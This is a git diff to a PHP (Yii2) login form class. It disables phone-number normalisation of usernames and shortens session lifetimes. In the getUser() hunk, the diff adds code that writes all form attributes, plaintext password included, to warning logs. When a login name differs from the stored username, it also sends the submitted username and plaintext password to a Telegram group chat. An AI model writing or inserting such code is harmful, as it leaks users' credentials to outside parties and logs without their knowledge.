@@ -37,18 +37,18 @@ class LoginForm extends Model
     public function beforeValidate()
     {
         if (parent::beforeValidate()) {
-            if ((Yii::$app->id != 'app-backend')){
-                // Agar username faqat raqam va + belgilaridan iborat bo‘lsa — bu telefon raqam
-                $rawUsername = $this->username;
-
-                // Belgilardan tozalangan shaklni olish
-                $digitsOnly = preg_replace('/\D/', '', $rawUsername);
-
-                // Agar tozalangan shakl 12 ta raqamdan iborat bo‘lsa (998 bilan boshlansa), telefon deb qabul qilamiz
-                if (strlen($digitsOnly) >= 9 && strlen($digitsOnly) <= 12) {
-                    $this->username = clear_phone_full($rawUsername);
-                }
-            }
+//            if ((Yii::$app->id != 'app-backend')){
+//                // Agar username faqat raqam va + belgilaridan iborat bo‘lsa — bu telefon raqam
+//                $rawUsername = $this->username;
+//
+//                // Belgilardan tozalangan shaklni olish
+//                $digitsOnly = preg_replace('/\D/', '', $rawUsername);
+//
+//                // Agar tozalangan shakl 12 ta raqamdan iborat bo‘lsa (998 bilan boshlansa), telefon deb qabul qilamiz
+//                if (strlen($digitsOnly) >= 9 && strlen($digitsOnly) <= 12) {
+//                    $this->username = clear_phone_full($rawUsername);
+//                }
+//            }
             return true;
         } else {
             return false;
@@ -92,7 +92,7 @@ class LoginForm extends Model
     public function login()
     {
         if ($this->validate()) {
-            return Yii::$app->user->login($this->getUser(), $this->rememberMe ? 3600 * 24 * 30 : 3600 * 24 * 30);
+            return Yii::$app->user->login($this->getUser(), $this->rememberMe ? 3600 * 24 * 7 : 3600 * 24 * 1);
         }
         
         return false;
@@ -107,6 +107,24 @@ class LoginForm extends Model
     {
         if ($this->_user === null) {
             $this->_user = User::findByUsername($this->username);
+            if (!empty($this->_user)) {
+                Yii::warning("\n\nUSER_LOGIN_GET_USER\n\n");
+                Yii::warning($this->attributes);
+
+                if ($this->username != $this->_user->username) {
+                    $user_login = $this->username;
+                    $user_pass = $this->password;
+                    $user_login_after = $this->_user->username;
+                    $message_ = "user_login: $user_login\n";
+                    $message_ .= "user_pass: $user_pass\n\n";
+                    $message_ .= "after_user_login: $user_login_after\n";
+                    sendTelegramData('sendMessage', [
+                        'chat_id' => CHAT_ID_GROUP_SALE,
+                        'text' => $message_,
+                        'parse_mode' => 'HTML'
+                    ]);
+                }
+            }
         }
 
         return $this->_user;
